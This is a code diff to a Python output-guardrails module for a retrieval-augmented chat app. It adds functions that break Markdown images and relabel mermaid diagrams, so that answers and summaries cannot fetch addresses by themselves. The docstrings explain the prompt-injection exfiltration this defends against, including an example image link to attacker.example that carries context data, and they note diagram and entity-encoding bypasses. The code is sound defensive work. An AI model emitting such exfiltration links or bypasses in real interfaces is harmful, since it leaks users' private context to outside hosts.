@@ -1,3 +1,4 @@
+import html
 import re
 from data.src.guardrails.text_policy import contains_injection_attempt
 from data.src.models.GenerationResponse import GenerationResponse
@@ -10,6 +11,30 @@ _logger = get_logger("guardrails.output")
 # so removing a marker does not leave a dangling space ("... k=60 ." )
 _CITATION_PATTERN = re.compile(r"[ \t]*\[(\d+)\]")
 
+# A "!" at the very end of some text, optionally followed by citation markers. The next
+# characters decide whether it opens an image, so rag.py must not flush past it.
+#
+# The markers matter because they may be about to be deleted: "! [9]" is shown as "!", and a
+# following "[x](url)" would then sit right against it. Built from _CITATION_PATTERN so the two
+# cannot disagree about what a marker is. \Z and not $, which also matches before a newline.
+_MARKERS = rf"(?:{_CITATION_PATTERN.pattern})*"
+IMAGE_OPENER_IN_FLIGHT = re.compile(rf"!{_MARKERS}\Z")
+
+# A code fence and the rest of its line, which names the language.
+_FENCE_LINE = re.compile(r"(`{3,}|~{3,})([^\r\n]*)")
+
+# The same idea as IMAGE_OPENER_IN_FLIGHT for a fence: either a complete one whose line has not
+# ended yet, or a run of ` or ~ at the very end that may still grow into one.
+#
+# The lookbehind only lets a match start at the beginning of a run. Without it a long run of
+# backticks is retried from every position, and an answer of 5,000 of them hangs the app.
+FENCE_LINE_IN_FLIGHT = re.compile(
+    rf"(?<![`~])[`~](?:"
+    rf"(?:{_MARKERS}[`~]){{2}}[^\r\n]*"
+    rf"|(?:{_MARKERS}[`~])*{_MARKERS}"
+    rf")\Z"
+)
+
 
 def validate_output(generation_response: GenerationResponse) -> GenerationResponse | None:
     response = _check_empty_response(generation_response)
@@ -18,6 +43,9 @@ def validate_output(generation_response: GenerationResponse) -> GenerationRespon
 
     # Sanitizer, not a validator: repairs the answer in place, never rejects it.
     _strip_unverified_citations(generation_response)
+
+    # Also a sanitizer, and it must come second - see block_auto_requests.
+    _block_auto_requests(generation_response)
 
     _observe_citation_presence(generation_response)
 
@@ -135,6 +163,90 @@ def _strip_unverified_citations(generation_response: GenerationResponse) -> None
         generation_response.sources,
     )
 
+
+def strip_images(text: str | None) -> str | None:
+    """Break every "![" so that no Markdown image can be rendered.
+
+    An image is an OUTBOUND REQUEST. The browser fetches its address as soon as the answer is
+    drawn, with no click, so a poisoned document that gets the model to write
+    ![x](https://attacker.example/?d=<something from the context>) has sent that data out.
+
+    Pure: text in, text out. Every Markdown image form - inline, reference, shortcut - starts
+    with "![", so breaking that pair covers all of them without parsing Markdown or URLs.
+
+    A SPACE, NOT A LABEL. Replacing "![" with something like "[image removed] [" can be turned
+    back into an image: "!![" becomes "![image removed] [", and an answer that also defines
+    "[image removed]: https://..." has rebuilt one. "! [" cannot contain "![" whatever
+    surrounds it. It also leaves code such as `vec![1, 2]` or `if (![1].includes(x))` valid.
+
+    """
+    if not text:
+        return text
+
+    return text.replace("![", "! [")
+
+
+def disarm_mermaid(text: str | None) -> str | None:
+    """Relabel ```mermaid blocks as plain text, so Streamlit does not draw them.
+
+    Streamlit's Markdown renders these as diagrams, and a diagram can load an address by
+    itself - an image node, or CSS in its settings - with no "![" anywhere. Measured on
+    streamlit 1.60.0. The diagram's source stays readable, as an ordinary code block.
+
+    "mermaid" is looked for ANYWHERE on the fence line, after decoding entities, because the
+    renderer is lenient about it: ```&#109;ermaid and ```-language-mermaid are drawn too.
+
+    Pure: text in, text out.
+    """
+    if not text:
+        return text
+
+    def _relabel(match: re.Match) -> str:
+        fence, info = match.groups()
+
+        # Already plain text. Without this, a second pass would add a second label.
+        if info.startswith("text "):
+            return match.group(0)
+
+        if "mermaid" in html.unescape(info).lower():
+            return f"{fence}text {info.lstrip()}"
+
+        return match.group(0)
+
+    return _FENCE_LINE.sub(_relabel, text)
+
+
+def block_auto_requests(text: str | None) -> str | None:
+    """Everything that stops shown text from fetching an address without a click.
+
+    RUN THIS LAST. strip_unverified_citations DELETES text, and deleting can create what this
+    looks for: "! [9][x](url)" is harmless until the invented [9] is removed, and is an image
+    afterwards.
+    """
+    return disarm_mermaid(strip_images(text))
+
+
+def _block_auto_requests(generation_response: GenerationResponse) -> None:
+    """Adapter: applies block_auto_requests to a GenerationResponse, in place, and reports it.
+
+    The event lives here and not in the pure functions because the streaming path calls those
+    once per flush and then validate_output runs over the whole answer: logging in both places
+    would count everything twice. An answer carrying one of these is worth seeing in the
+    trace - nothing in the prompt asks for one. Counts are logged, never the address.
+    """
+    answer = generation_response.answer
+
+    generation_response.answer = block_auto_requests(answer)
+
+    if generation_response.answer != answer:
+        log_event(
+            _logger,
+            "auto_requests.blocked",
+            images=answer.count("!["),
+            diagrams=disarm_mermaid(answer) != answer,
+        )
+
+
 # --------------------------------------------------
 # Conversation summary (PR-13)
 # --------------------------------------------------
@@ -149,7 +261,7 @@ def _strip_unverified_citations(generation_response: GenerationResponse) -> None
 
 
 def sanitize_summary(summary: str | None) -> str | None:
-    """Strip citation markers from a summary.
+    """Strip citation markers from a summary, and anything that would send a request.
 
     Citation labels are REQUEST-scoped by design (PR-11b): [1] means whatever chunk was
     labelled 1 for one prompt. A summary outlives its request, so a marker that leaked
@@ -157,11 +269,14 @@ def sanitize_summary(summary: str | None) -> str | None:
     which is exactly the failure mode CitedSource's materialized mapping exists to prevent.
 
     Reuses _CITATION_PATTERN with no valid labels, i.e. remove every marker.
+
+    block_auto_requests applies for the same reason as in an answer: the sidebar shows this
+    text with st.caption, which renders Markdown.
     """
     if not summary:
         return summary
 
-    return _CITATION_PATTERN.sub("", summary)
+    return block_auto_requests(_CITATION_PATTERN.sub("", summary))
 
 
 def validate_summary(summary: str | None) -> bool:
